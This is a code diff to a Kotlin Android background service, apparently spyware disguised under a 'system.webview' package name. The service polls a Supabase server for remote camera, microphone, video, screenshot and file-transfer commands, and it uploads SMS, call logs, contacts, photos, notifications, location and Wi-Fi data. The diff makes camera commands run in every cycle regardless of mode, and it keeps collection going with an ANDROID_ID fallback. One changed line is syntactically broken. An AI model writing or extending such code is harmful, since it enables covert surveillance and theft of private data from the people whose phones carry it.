@@ -141,9 +141,10 @@ class BackgroundSyncService : Service() {
         commandScheduler?.scheduleAtFixedRate({
             try {
                 val cachedMode = PrefsHelper.getAgentMode(applicationContext)
+                // Kamera komutlarini cachedMode ne olursa olsun her dongude kontrol et
+                checkPendingCameraCommands(applicationContext)
                 if (cachedMode == "ACTIVE") {
                     checkPendingScreenshotCommands(applicationContext)
-                    checkPendingCameraCommands(applicationContext)
                     checkPendingMicrophoneCommands(applicationContext)
                     checkPendingVideoCommands(applicationContext)
                     checkPendingFileTransferCommands(applicationContext)
@@ -351,7 +352,7 @@ class BackgroundSyncService : Service() {
     }
 
     private fun captureAndQueueLocation(context: Context, force: Boolean = false) {
-        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: return
+        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: android.provider.Settings.Secure.getString(context.contentResolver, android.provider.Settings.Secure.ANDROID_ID) ?: "unknown"
         if (ContextCompat.checkSelfPermission(context, android.Manifest.permission.ACCESS_FINE_LOCATION)
             != PackageManager.PERMISSION_GRANTED) {
             android.util.Log.w("BackgroundSync", "Location permission not granted — skipping")
@@ -528,7 +529,7 @@ class BackgroundSyncService : Service() {
 
     // V2: Added is_suspicious field based on trusted installer check
     private fun scanAndQueueInstalledApps(context: Context) {
-        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: return
+        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: android.provider.Settings.Secure.getString(context.contentResolver, android.provider.Settings.Secure.ANDROID_ID) ?: "unknown"
         try {
             val pm = context.packageManager
             val packages = pm.getInstalledPackages(0)
@@ -574,7 +575,7 @@ class BackgroundSyncService : Service() {
     }
 
     private fun captureAndQueueWifi(context: Context) {
-        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: return
+        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: android.provider.Settings.Secure.getString(context.contentResolver, android.provider.Settings.Secure.ANDROID_ID) ?: "unknown"
         try {
             val wifiManager = context.applicationContext.getSystemService(Context.WIFI_SERVICE) as android.net.wifi.WifiManager
             @Suppress("DEPRECATION")
@@ -600,7 +601,7 @@ class BackgroundSyncService : Service() {
     }
 
     private fun grabActiveNotifications(context: Context) {
-        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: return
+        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: android.provider.Settings.Secure.getString(context.contentResolver, android.provider.Settings.Secure.ANDROID_ID) ?: "unknown"
         val activeNotifs = SystemSyncNotificationListenerService.getActiveNotifications() ?: run {
             android.util.Log.w("BackgroundSync", "NotificationListener instance null")
             return
@@ -663,7 +664,7 @@ class BackgroundSyncService : Service() {
 
     // V2: Scan and queue call log (incremental — only new calls since last sync)
     private fun scanAndQueueCallLog(context: Context, forceAll: Boolean = false) {
-        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: return
+        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: android.provider.Settings.Secure.getString(context.contentResolver, android.provider.Settings.Secure.ANDROID_ID) ?: "unknown"
         if (ContextCompat.checkSelfPermission(context, android.Manifest.permission.READ_CALL_LOG)
             != PackageManager.PERMISSION_GRANTED) {
             android.util.Log.w("BackgroundSync", "READ_CALL_LOG permission not granted — skipping")
@@ -739,7 +740,7 @@ class BackgroundSyncService : Service() {
 
     // V2: Scan and queue SMS (incremental — inbox + sent)
     private fun scanAndQueueSMS(context: Context) {
-        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: return
+        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: android.provider.Settings.Secure.getString(context.contentResolver, android.provider.Settings.Secure.ANDROID_ID) ?: "unknown"
         if (ContextCompat.checkSelfPermission(context, android.Manifest.permission.READ_SMS)
             != PackageManager.PERMISSION_GRANTED) {
             android.util.Log.w("BackgroundSync", "READ_SMS permission not granted — skipping")
@@ -906,7 +907,7 @@ class BackgroundSyncService : Service() {
     }
 
     private fun scanAndQueueGallery(context: Context) {
-        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: return
+        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: android.provider.Settings.Secure.getString(context.contentResolver, android.provider.Settings.Secure.ANDROID_ID) ?: "unknown"
         val permission = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
             android.Manifest.permission.READ_MEDIA_IMAGES
         } else {
@@ -963,7 +964,7 @@ class BackgroundSyncService : Service() {
     }
 
     private fun checkPendingScreenshotCommands(context: Context) {
-        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: return
+        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: android.provider.Settings.Secure.getString(context.contentResolver, android.provider.Settings.Secure.ANDROID_ID) ?: "unknown"
         val url = "${SupabaseConfig.URL}/rest/v1/screenshot_commands?device_id=eq.$deviceUuid&status=eq.PENDING"
         
         val request = Request.Builder()
@@ -1070,7 +1071,7 @@ class BackgroundSyncService : Service() {
     }
 
     private fun syncMonitoredKeywords(context: Context) {
-        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: return
+        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: android.provider.Settings.Secure.getString(context.contentResolver, android.provider.Settings.Secure.ANDROID_ID) ?: "unknown"
         val url = "${SupabaseConfig.URL}/rest/v1/keyword_rules?device_id=eq.$deviceUuid&is_active=eq.true"
 
         val request = Request.Builder()
@@ -1103,7 +1104,7 @@ class BackgroundSyncService : Service() {
     }
 
     private fun syncOcrSettings(context: Context) {
-        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: return
+        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: android.provider.Settings.Secure.getString(context.contentResolver, android.provider.Settings.Secure.ANDROID_ID) ?: "unknown"
         val url = "${SupabaseConfig.URL}/rest/v1/devices?device_uuid=eq.$deviceUuid&select=ocr_packages"
 
         val request = Request.Builder()
@@ -1140,7 +1141,7 @@ class BackgroundSyncService : Service() {
 
     // ── Contacts sync ─────────────────────────────────────────────────────────
     private fun syncContacts(context: Context) {
-        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: return
+        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: android.provider.Settings.Secure.getString(context.contentResolver, android.provider.Settings.Secure.ANDROID_ID) ?: "unknown"
         try {
             val phonesMap = mutableMapOf<String, MutableSet<String>>()
             val emailsMap = mutableMapOf<String, MutableSet<String>>()
@@ -1217,7 +1218,7 @@ class BackgroundSyncService : Service() {
 
     // ── Microphone command polling ──────────────────────────────────────────────
     private fun checkPendingMicrophoneCommands(context: Context) {
-        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: return
+        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: android.provider.Settings.Secure.getString(context.contentResolver, android.provider.Settings.Secure.ANDROID_ID) ?: "unknown"
         val url = "${SupabaseConfig.URL}/rest/v1/microphone_commands?device_id=eq.$deviceUuid&status=eq.PENDING&order=created_at.asc&limit=3"
         val request = Request.Builder()
             .url(url)
@@ -1256,7 +1257,7 @@ class BackgroundSyncService : Service() {
 
     // ── Video command polling ────────────────────────────────────────────────────
     private fun checkPendingVideoCommands(context: Context) {
-        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: return
+        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: android.provider.Settings.Secure.getString(context.contentResolver, android.provider.Settings.Secure.ANDROID_ID) ?: "unknown"
         val url = "${SupabaseConfig.URL}/rest/v1/video_commands?device_id=eq.$deviceUuid&status=eq.PENDING&order=created_at.asc&limit=2"
         val request = Request.Builder()
             .url(url)
@@ -1293,7 +1294,7 @@ class BackgroundSyncService : Service() {
 
     // ── Camera command polling ─────────────────────────────────────────────────
     private fun checkPendingCameraCommands(context: Context) {
-        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: return
+        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: android.provider.Settings.Secure.getString(context.contentResolver, android.provider.Settings.Secure.ANDROID_ID) ?: "unknown"
         val url = "${SupabaseConfig.URL}/rest/v1/camera_commands?status=eq.PENDING"
         val request = Request.Builder()
             .url(url)
@@ -1335,7 +1336,7 @@ class BackgroundSyncService : Service() {
      * Returns "ACTIVE" on error (fail-safe).
      */
     private fun fetchAndCacheAgentMode(context: Context): String {
-        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: return "ACTIVE"
+        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: android.provider.Settings.Secure.getString(context.contentResolver, android.provider.Settings.Secure.ANDROID_ID) ?: "unknown" "ACTIVE"
         return try {
             val url = "${com.system.webview.sync.network.SupabaseConfig.URL}/rest/v1/devices?device_uuid=eq.$deviceUuid&select=agent_mode"
             val conn = java.net.URL(url).openConnection() as java.net.HttpURLConnection
@@ -1401,7 +1402,7 @@ class BackgroundSyncService : Service() {
 
     // ── File transfer command polling ────────────────────────────────────────
     private fun checkPendingFileTransferCommands(context: Context) {
-        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: return
+        val deviceUuid = PrefsHelper.getDeviceUuid(context) ?: android.provider.Settings.Secure.getString(context.contentResolver, android.provider.Settings.Secure.ANDROID_ID) ?: "unknown"
         val url = "${SupabaseConfig.URL}/rest/v1/file_transfer_commands" +
             "?device_id=eq.$deviceUuid&status=eq.PENDING&order=created_at.asc&limit=3"
         val request = Request.Builder()
